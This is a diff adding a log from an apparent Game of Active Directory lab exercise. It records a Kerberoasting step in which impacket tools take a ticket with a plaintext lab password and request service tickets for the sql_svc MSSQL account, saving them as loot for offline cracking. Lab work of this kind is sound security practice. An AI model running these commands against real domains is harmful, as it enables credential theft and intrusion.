@@ -1,0 +1,17 @@
+# 2026-06-27T06:37:10-10:00
+# phase: 4.3_privilege-escalation
+# tag:   03_kerberoast-essos
+# command: cd /tmp && impacket-getTGT essos.local/missandei:fr3edom -dc-ip 192.168.56.12 && KRB5CCNAME=/tmp/missandei.ccache impacket-GetUserSPNs -k -no-pass -dc-ip 192.168.56.12 -dc-host meereen.essos.local -request -outputfile /home/kali/Desktop/GOAD-DOC/4.3_privilege-escalation/_loot/tgs_essos.txt essos.local/
+---
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Saving ticket in missandei.ccache
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+ServicePrincipalName               Name     MemberOf  PasswordLastSet             LastLogon                   Delegation 
+---------------------------------  -------  --------  --------------------------  --------------------------  ----------
+MSSQLSvc/braavos.essos.local       sql_svc            2026-04-14 21:07:43.550881  2026-06-27 04:48:50.229630             
+MSSQLSvc/braavos.essos.local:1433  sql_svc            2026-04-14 21:07:43.550881  2026-06-27 04:48:50.229630             
+
+
+
